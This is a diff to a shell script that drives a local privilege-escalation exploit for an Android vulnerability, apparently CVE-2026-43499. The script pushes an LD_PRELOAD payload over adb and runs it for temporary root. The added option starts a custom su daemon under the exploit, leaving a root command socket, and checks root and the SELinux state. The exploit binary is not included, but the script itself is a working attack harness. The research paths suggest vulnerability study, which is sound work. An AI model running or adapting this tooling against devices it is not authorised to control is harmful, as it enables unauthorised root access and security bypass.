@@ -5,6 +5,7 @@
 #
 #   ./run-root.sh                 # single attached device
 #   ./run-root.sh -s <serial>     # choose a device
+#   ./run-root.sh -d              # start the userspace su daemon
 #   ./run-root.sh -k              # keep the pushed payload on the device
 #   ./run-root.sh -h              # help
 #
@@ -24,12 +25,14 @@ cd "$ROOT"
 
 SERIAL=""
 KEEP=0
+DAEMON=0
 while [ $# -gt 0 ]; do
     case "$1" in
         -s|--serial) SERIAL=${2:-}; [ -n "$SERIAL" ] || { echo "-s needs a value" >&2; exit 2; }; shift 2 ;;
+        -d|--daemon) DAEMON=1; shift ;;
         -k|--keep) KEEP=1; shift ;;
         -h|--help)
-            sed -n '2,15p' "$0" | sed 's/^# \{0,1\}//'
+            sed -n '2,17p' "$0" | sed 's/^# \{0,1\}//'
             exit 0 ;;
         *) echo "unknown option: $1 (try -h)" >&2; exit 2 ;;
     esac
@@ -37,6 +40,7 @@ done
 
 DEV_TMP=${DEV_TMP:-/data/local/tmp}
 BIN=${BIN:-research/cve-2026-43499/attempt/exploit/preload.so}
+SU_BIN=${SU_BIN:-research/cve-2026-43499/attempt/exploit/su}
 PAYLOAD=lspriv-root.so
 
 step() { printf '==> %s\n' "$*"; }
@@ -61,6 +65,29 @@ ok "boot completed"
 step "push payload"
 "${ADB[@]}" push "$BIN" "$DEV_TMP/$PAYLOAD" >/dev/null
 ok "$DEV_TMP/$PAYLOAD"
+
+if [ "$DAEMON" = 1 ]; then
+    [ -f "$SU_BIN" ] || die "su binary missing: $SU_BIN (run make -C research/cve-2026-43499/attempt/exploit)"
+    "${ADB[@]}" push "$SU_BIN" "$DEV_TMP/su" >/dev/null
+    "${ADB[@]}" shell "chmod 755 $DEV_TMP/su" >/dev/null
+    step "start userspace su daemon (the exploit roots the daemon process)"
+    "${ADB[@]}" shell "cd $DEV_TMP && rm -f temp_su.sock su_daemon.log && LSPRIV_PERMISSIVE=1 LD_PRELOAD=./$PAYLOAD setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &" || true
+    ready=0
+    for _ in $(seq 1 60); do
+        if "${ADB[@]}" shell "test -S $DEV_TMP/temp_su.sock" 2>/dev/null; then ready=1; break; fi
+        sleep 2
+    done
+    if [ "$ready" != 1 ]; then
+        "${ADB[@]}" shell "tail -5 $DEV_TMP/su_daemon.log" 2>/dev/null | sed 's/^/  /'
+        die "su daemon socket did not appear"
+    fi
+    ok "socket ready"
+    step "verify"
+    "${ADB[@]}" shell "cd $DEV_TMP && ./su -c id" | sed 's/^/  /'
+    "${ADB[@]}" shell 'p=$(pidof su); set -- $p; echo "daemon pid=$1 sid=$(cat /proc/$1/attr/current 2>/dev/null)"; getenforce' | sed 's/^/  /'
+    ok "userspace su: $DEV_TMP/su -c '<cmd>' (session-scoped; reboot clears)"
+    exit 0
+fi
 
 step "run exploit (about a minute; temporary root)"
 out=$("${ADB[@]}" shell "cd $DEV_TMP && LD_PRELOAD=./$PAYLOAD id" 2>&1 || true)
